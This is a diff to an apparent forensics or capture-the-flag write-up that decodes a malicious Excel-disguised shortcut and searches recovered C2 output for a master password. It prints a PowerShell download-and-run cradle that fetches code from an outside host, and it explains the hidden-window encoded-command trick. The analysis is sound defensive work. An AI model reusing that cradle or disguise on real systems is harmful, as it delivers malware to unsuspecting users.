@@ -131,7 +131,13 @@ Icon location: C:\Users\Administrator\Desktop\excel.ico
 - `-nop -windowstyle hidden -enc` runs PowerShell with no profile, no window, and an **encoded command**.
 - The icon is an Excel icon, so the shortcut looks like a spreadsheet.
 
-The encoded block is Base64 of UTF-16 text. Decoded:
+The encoded block is Base64 of UTF-16 text (PowerShell's `-enc` expects UTF-16LE, which is why a plain `base64 -d` shows a letter followed by a null byte). To decode it, paste the block after `-enc` and convert from UTF-16:
+
+```bash
+echo 'aQBlAHgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkALgBkAG8AdwBuAGwAbwBhAGQAcwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZgBpAGwAZQBzAC4AYgBwAGEAawBjAGEAZwBpAG4AZwAuAHgAeQB6AC8AdQBwAGQAYQB0AGUAJwApAA==' | base64 -d | iconv -f UTF-16LE -t UTF-8
+```
+
+Decoded:
 
 ```
 iex (new-object net.webclient).downloadstring('http://files.bpakcaging.xyz/update')
@@ -270,7 +276,23 @@ The result is a readable transcript of every command output, including the full 
 
 ## 🔑 6. Recovering the master password
 
-A search through the transcript shows two password-like values:
+The decoded transcript `c2_output.txt` is long, and a plain `grep` for `password` also matches the Seatbelt help text. It is more useful to split the file into its blocks (each starts with `=== <time>`) and print only the lines that look like credentials. The script is saved to a file so the shell does not interfere with the backslashes and the `|` in the pattern:
+
+```bash
+cat > find_note.py <<'EOF'
+import re
+t = open("c2_output.txt", errors="ignore").read()
+for b in t.split("=== "):
+    if re.search(r"plum|Sticky|NOTE|\\Id=|Master|password", b, re.I):
+        print("--- block", b[:12].strip().replace("\n", " "), "len", len(b))
+        for line in b.splitlines():
+            if re.search(r"master|password|\\Id=|keepass|kdbx", line, re.I):
+                print("   ", line[:200])
+EOF
+python3 find_note.py | head -60
+```
+
+Most blocks are Seatbelt output. Two matter: the `CredEnum` block, and a short block near the end (about 1374 seconds into the capture) that holds the Sticky Notes rows. Two password-like values come out:
 
 ![Sticky note master password](images/13-sticky-note-master-password.webp)
 
